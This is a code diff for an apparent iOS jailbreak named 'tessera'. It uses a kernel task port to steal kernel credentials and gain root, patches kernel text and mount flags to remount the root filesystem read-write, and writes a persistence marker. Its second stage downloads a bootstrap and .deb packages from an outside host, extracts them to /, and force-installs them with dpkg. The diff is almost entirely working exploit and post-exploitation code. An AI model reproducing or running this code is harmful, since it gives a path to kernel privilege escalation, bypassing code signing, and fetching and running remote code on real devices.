@@ -27,6 +27,8 @@ extern int phys_init(uint32_t ucred, uint32_t kernproc, uint32_t kb);
 extern int ktext_byte(uint32_t va, uint8_t b);
 extern uint32_t kvtophys(uint32_t va);
 extern uint32_t phys_mbase(void);
+static void tf_mlog(const char *line);
+void phys_log(const char *m) { tf_mlog(m); }
 extern uint32_t phys_ttep(void);
 extern mach_port_t sock_port_get_tfp0(kptr_t *);
 extern void init_kernel_memory(mach_port_t);
@@ -874,6 +876,7 @@ static mach_port_t tf_root(uint32_t *kb_out, uint32_t *mp_out)
     if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
     if (kproc) kvread32(tp, kproc + 0x98, &kcred);
     if (myproc && kcred) { kvwrite32(tp, myproc + 0x98, kcred); setuid(0); setgid(0); }
+    g_tfp0 = tp; g_my_ucred = kcred; g_kernproc = kproc;
     uint32_t vn = 0, mp = 0, mf = 0, mk = 0;
     kvread32(tp, kva_of(kb, 0x80456138u), &vn);
     if (vn) kvread32(tp, vn + 0x84, &mp);
@@ -923,48 +926,6 @@ int tessera_run(unsigned char *data, unsigned len)
     kvread32(tp, kva_of(kb, 0x803fe20cu), &enf);
     if (mp) kvread32(tp, mp + 0x38, &mf2);
 
-    /* Physical map (ported from procyon stage3): needed for kernel-text
-       writes, and proves the mapping before we touch mount(). */
-    int pr = phys_init(g_my_ucred, g_kernproc, kb);
-    NSLog(@"TESSERA-RUN phys=%d", pr);
-    {
-        char pl[200];
-        snprintf(pl, sizeof pl, "phys=%d mbase=0x%x ttep=0x%x", pr,
-                 (unsigned)phys_mbase(), (unsigned)phys_ttep());
-        tf_mlog(pl);
-    }
-    if (pr == 0) {
-        /* procyon's mount_patch: turn the conditional branch into an
-           unconditional one so mount("/", rw) is allowed. */
-        int mp1 = ktext_byte(kb + 0x1020e2 + 1, 0xe0);
-        NSLog(@"TESSERA-RUN mountpatch=%d", mp1);
-        tf_mlog(mp1 == 0 ? "mountpatch ok" : "mountpatch fail");
-    }
-
-    /* Real remount.  mount("/", rw) is refused by a compile-time SECURE_KERNEL
-       check that only fires while the root mount has MNT_ROOTFS set; clearing
-       that bit lets the normal HFS update path run (journal started, writes
-       actually reach the volume instead of dying in the buffer cache). */
-    uint32_t mf0 = 0;
-    if (mp) kvread32(tp, mp + 0x38, &mf0);
-    if (mp) kvwrite32(tp, mp + 0x38, mf0 & ~0x4000u);
-    char margs[64];
-    memset(margs, 0, sizeof margs);
-    tf_mlog("pre-mount");
-    errno = 0;
-    int mr = mount("hfs", "/", MNT_UPDATE, margs);
-    int merr = errno;
-    tf_mlog(mr == 0 ? "post-mount ok" : "post-mount failed");
-    uint32_t mf3 = 0;
-    if (mp) kvread32(tp, mp + 0x38, &mf3);
-    NSLog(@"TESSERA-RUN remount r=%d errno=%d mf 0x%08x -> 0x%08x", mr, merr,
-          (unsigned)mf0, (unsigned)mf3);
-    {
-        char rl2[160];
-        snprintf(rl2, sizeof rl2, "remount r=%d errno=%d mf=0x%08x", mr, merr, (unsigned)mf3);
-        tf_mlog(rl2);
-    }
-
     char tgt[256]; tgt[0] = 0;
     ssize_t rl = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", tgt, sizeof tgt - 1);
     if (rl > 0) tgt[rl] = 0;
@@ -973,10 +934,9 @@ int tessera_run(unsigned char *data, unsigned len)
     int loader_ok = (rl > 0 && strcmp(tgt, "/usr/sbin/racoon") == 0);
     NSLog(@"TESSERA-RUN enforce=0x%x mflag=0x%08x procyon=%d loader=%d ->%s uid=%d",
           (unsigned)enf, (unsigned)mf2, have, loader_ok, tgt, getuid());
-
     char line[320];
-    snprintf(line, sizeof line, "run enforce=0x%x mflag=0x%08x procyon=%d loader=%d ->%s",
-             (unsigned)enf, (unsigned)mf2, have, loader_ok, tgt);
+    snprintf(line, sizeof line, "run enforce=0x%x mflag=0x%08x procyon=%d loader=%d mark=%d ->%s",
+             (unsigned)enf, (unsigned)mf2, have, loader_ok, access("/usr/.tessera-persist", F_OK), tgt);
     tf_mlog(line);
 
     if (!g_data || g_len < 8) { NSLog(@"TESSERA-RUN no payload"); return -3; }
@@ -1010,14 +970,6 @@ int tessera_run(unsigned char *data, unsigned len)
         return -4;
     }
 
-    if (have && loader_ok && enf != 0) {
-        /* already staged but the boot chain did not patch: re-extract anyway,
-           never write procyon's SpringBoard-disable plist (it leaves the
-           phone headless and there is no shell on stock to undo it) */
-        NSLog(@"TESSERA-RUN staged but enforce=0x%x; re-extracting", (unsigned)enf);
-        tf_mlog("staged but not patched; re-extracting (no disable plist)");
-    }
-
     if (enf == 0 && have) {
         NSLog(@"TESSERA-RUN UNTETHER-ACTIVE (enforce=0)");
         tf_mlog("untether active: enforce=0");
@@ -1026,7 +978,96 @@ int tessera_run(unsigned char *data, unsigned len)
         return 0;
     }
 
-    /* phase 1: everything except the SpringBoard-disable plist */
+
+
+    /* Physical map (ported from procyon stage3): optional, used for the
+       kernel-text mount patch when it initialises. */
+    int pr = phys_init(g_my_ucred, g_kernproc, kb);
+    NSLog(@"TESSERA-RUN phys=%d", pr);
+    {
+        char pl[200];
+        snprintf(pl, sizeof pl, "phys=%d mbase=0x%x ttep=0x%x", pr,
+                 (unsigned)phys_mbase(), (unsigned)phys_ttep());
+        tf_mlog(pl);
+    }
+    if (pr == 0) {
+        uint32_t before = 0, after = 0;
+        kvread32(tp, kb + 0x1020e2u, &before);
+        int mp1 = ktext_byte(kb + 0x1020e2 + 1, 0xe0);
+        kvread32(tp, kb + 0x1020e2u, &after);
+        NSLog(@"TESSERA-RUN mountpatch=%d 0x%08x -> 0x%08x", mp1, before, after);
+        char ml[96];
+        snprintf(ml, sizeof ml, "mountpatch %d 0x%08x->0x%08x", mp1, before, after);
+        tf_mlog(ml);
+    }
+
+    /* Real remount, last: clearing MNT_ROOTFS skips the compile-time
+       SECURE_KERNEL rw check, so mount(MNT_UPDATE) runs the normal HFS
+       update path and the pending writes are committed. */
+    uint32_t mf0 = 0;
+    if (mp) kvread32(tp, mp + 0x38, &mf0);
+    if (pr != 0) {
+        /* no text patch: clearing MNT_ROOTFS is the only way past the
+           SECURE_KERNEL check (and usually a no-op) */
+        if (mp) kvwrite32(tp, mp + 0x38, mf0 & ~0x4000u);
+        tf_mlog("remount: no patch, cleared MNT_ROOTFS");
+    } else {
+        tf_mlog("remount: mount_patch, MNT_ROOTFS kept");
+    }
+    /* HFS wants a pointer to the device path (procyon's remount_rootfs),
+       not a zeroed args struct: without it mount(MNT_UPDATE) reports success
+       but the device stays open read-only. */
+    const char *devpath = "/dev/disk0s1s1";
+    const char *darg = devpath;
+    tf_mlog("pre-mount");
+    errno = 0;
+    int mr = mount("hfs", "/", MNT_UPDATE, &darg);
+    int merr = errno;
+    tf_mlog(mr == 0 ? "post-mount ok" : "post-mount failed");
+    uint32_t mf3 = 0;
+    if (mp) kvread32(tp, mp + 0x38, &mf3);
+    NSLog(@"TESSERA-RUN remount r=%d errno=%d mf 0x%08x -> 0x%08x", mr, merr,
+          (unsigned)mf0, (unsigned)mf3);
+    {
+        char rl3[200];
+        snprintf(rl3, sizeof rl3, "remount r=%d errno=%d mf=0x%08x wok=%d", mr, merr,
+                 (unsigned)mf3, access("/", W_OK));
+        tf_mlog(rl3);
+    }
+    /* Find the HFS mount (mp->mnt_data): its first word is hfs_flags and
+       HFS_READ_ONLY is bit 0.  If it is still set, mount() did not really
+       upgrade the volume. */
+    {
+        uint32_t hfsmp = 0, hflags = 0, hblk = 0;
+        for (uint32_t off = 0x40; off < 0x600 && mp && !hfsmp; off += 4) {
+            uint32_t p = 0;
+            if (kvread32(tp, mp + off, &p) != 0 || p < 0x80000000u) continue;
+            uint32_t blk = 0, fl = 0, lo = 0, hi = 0;
+            if (kvread32(tp, p, &fl) != 0) continue;
+            kvread32(tp, p + 4, &blk);
+            if (blk != 0x200 && blk != 0x400 && blk != 0x800 && blk != 0x1000) continue;
+            kvread32(tp, p + 8, &lo);
+            kvread32(tp, p + 12, &hi);
+            if (hi != 0 || lo < 1000) continue;
+            hfsmp = p; hflags = fl; hblk = blk;
+        }
+        char hl[160];
+        snprintf(hl, sizeof hl, "hfsmp=0x%x flags=0x%x blk=0x%x", (unsigned)hfsmp,
+                 (unsigned)hflags, (unsigned)hblk);
+        tf_mlog(hl);
+        if (hfsmp && (hflags & 1u)) {
+            kvwrite32(tp, hfsmp, hflags & ~1u);
+            tf_mlog("hfs: cleared HFS_READ_ONLY");
+        }
+    }
+
+    /* write a marker and flush it, so the next boot can prove persistence */
+    tf_write("/usr/.tessera-persist", "tessera\n", 8, 0644);
+
+    /* phase 1 first: write the file set into the buffer cache (cheap), then
+       remount the rootfs rw and sync so the dirty pages are journalled to
+       the volume.  Doing 6.5 MB of HFS writes on a freshly remounted root
+       is what killed the process last time. */
     g_untar_skip_danger = 1;
     int er = extract_tgz(procyon_path, "/");
     g_untar_skip_danger = 0;
@@ -1040,7 +1081,8 @@ int tessera_run(unsigned char *data, unsigned len)
              er, g_untar_errors, g_untar_fsync_errors, st3, t2);
     tf_mlog(line);
     tf_write("/var/root/.tessera-phase1", "1\n", 2, 0644);
-    sync(); sleep(2); reboot(0);
+
+    sync(); sleep(3); reboot(0);
     while (1) sleep(1);
     return 0;
 }
@@ -1192,4 +1234,133 @@ int tessera_remount_test(void)
     if (statfs("/", &b) == 0)
         NSLog(@"RM after flags=0x%x ro=%d", b.f_flags, !!(b.f_flags & MNT_RDONLY));
     return 0x524d;
+}
+
+/* ---- Stage 2: the untether has patched AMFI, so unsigned exec works.
+   Download the bootstrap natively, install it with dpkg, point APT at the
+   Breakfast repo. ------------------------------------------------------- */
+
+static int tf_download(const char *url, const char *path)
+{
+    @autoreleasepool {
+        NSURL *u = [NSURL URLWithString:[NSString stringWithUTF8String:url]];
+        if (!u) return -1;
+        NSData *d = [NSData dataWithContentsOfURL:u];
+        if (!d || d.length < 16) return -2;
+        int fd = open(path, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+        if (fd < 0) return -3;
+        const char *b = (const char *)d.bytes;
+        size_t n = d.length, off = 0;
+        while (off < n) { ssize_t w = write(fd, b + off, n - off); if (w <= 0) break; off += (size_t)w; }
+        fsync(fd);
+        close(fd);
+        return (int)d.length;
+    }
+}
+
+__attribute__((visibility("default")))
+int tessera_finish(unsigned char *data, unsigned len)
+{
+    g_data = data; g_len = len;
+    uint32_t kb = 0, mp = 0;
+    mach_port_t tp = tf_root(&kb, &mp);
+    if (tp == MACH_PORT_NULL) { return -1; }
+    tf_mlog("finish-enter");
+
+    uint32_t enf = 0xffffffffu;
+    kvread32(tp, kva_of(kb, 0x803fe20cu), &enf);
+    char l[260];
+    char lt[256]; lt[0] = 0;
+    ssize_t lr = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", lt, sizeof lt - 1);
+    if (lr > 0) lt[lr] = 0;
+    snprintf(l, sizeof l, "finish enforce=0x%x procyon=%d loader->%s stage3=%d dpkg=%d breakfast=%d",
+             (unsigned)enf, access("/usr/bin/procyon", F_OK), lt,
+             access("/var/root/procyon/stage3.bin", F_OK),
+             access("/usr/bin/dpkg", X_OK),
+             access("/Applications/Breakfast.app/Breakfast", X_OK));
+    NSLog(@"TESSERA-FINISH %s", l);
+    tf_mlog(l);
+
+    if (enf != 0) {
+        tf_mlog("finish: kernel not patched; reboot and try again");
+        sync(); sleep(2); reboot(0);
+        while (1) sleep(1);
+        return 0;
+    }
+
+    const char *tmp = getenv("TMPDIR");
+    if (!tmp) tmp = "/tmp/";
+    char dir[512];
+    snprintf(dir, sizeof dir, "%stessera", tmp);
+    mkdir(dir, 0755);
+    char pth[640];
+
+    snprintf(pth, sizeof pth, "%s/stage0.tar", dir);
+    int r0 = tf_download("https://tessera.nnx.fyi/__stage0.tar", pth);
+    snprintf(l, sizeof l, "finish stage0 dl=%d", r0);
+    NSLog(@"TESSERA-FINISH %s", l);
+    tf_mlog(l);
+    if (r0 <= 0) {
+        tf_mlog("finish: download failed - no network from the page process");
+        sync(); sleep(2); reboot(0);
+        while (1) sleep(1);
+        return 0;
+    }
+    int er = extract_tgz(pth, "/");
+    snprintf(l, sizeof l, "finish stage0 extract rc=%d errs=%d dpkg=%d", er,
+             g_untar_errors, access("/usr/bin/dpkg", X_OK));
+    NSLog(@"TESSERA-FINISH %s", l);
+    tf_mlog(l);
+
+    char paths[8][640];
+    int npaths = 0;
+    for (unsigned i = 0; i < NITEMS && npaths < 7; i++) {
+        if (strstr(items[i].name, "procyon")) continue;
+        if (!strstr(items[i].name, ".deb")) continue;
+        snprintf(paths[npaths], sizeof paths[npaths], "%s/%s", dir, items[i].name);
+        char url[300];
+        snprintf(url, sizeof url, "https://tessera.nnx.fyi/%s", items[i].name);
+        int r = tf_download(url, paths[npaths]);
+        snprintf(l, sizeof l, "finish deb %s dl=%d", items[i].name, r);
+        NSLog(@"TESSERA-FINISH %s", l);
+        if (r > 0) npaths++;
+    }
+    snprintf(l, sizeof l, "finish debs=%d", npaths);
+    NSLog(@"TESSERA-FINISH %s", l);
+    tf_mlog(l);
+
+    int st = -1;
+    if (npaths > 0) {
+        char logp[560];
+        snprintf(logp, sizeof logp, "%s/install.log", dir);
+        unlink(logp);
+        char *argv[16];
+        int n = 0;
+        argv[n++] = "/usr/bin/dpkg"; argv[n++] = "-i";
+        argv[n++] = "--force-confdef"; argv[n++] = "--force-confold"; argv[n++] = "--force-depends";
+        for (int i = 0; i < npaths; i++) argv[n++] = paths[i];
+        argv[n] = NULL;
+        for (int attempt = 1; attempt <= 3; attempt++) {
+            st = run(argv, logp);
+            snprintf(l, sizeof l, "finish dpkg attempt %d status=%d", attempt, st);
+            NSLog(@"TESSERA-FINISH %s", l);
+            if (st == 0) break;
+            sleep(2);
+        }
+        tf_mlog(l);
+    }
+
+    const char *src = "deb http://apps.nnx.fyi/repo/ ./\n";
+    mkdir("/etc/apt/sources.list.d", 0755);
+    int fd = open("/etc/apt/sources.list.d/breakfast.list", O_CREAT | O_WRONLY | O_TRUNC, 0644);
+    if (fd >= 0) { (void)!write(fd, src, strlen(src)); fsync(fd); close(fd); }
+
+    snprintf(l, sizeof l, "finish done dpkg=%d apt=%d breakfast=%d", st,
+             access("/usr/bin/apt-get", X_OK),
+             access("/Applications/Breakfast.app/Breakfast", X_OK));
+    NSLog(@"TESSERA-FINISH %s", l);
+    tf_mlog(l);
+    sync(); sleep(2); reboot(0);
+    while (1) sleep(1);
+    return 0;
 }
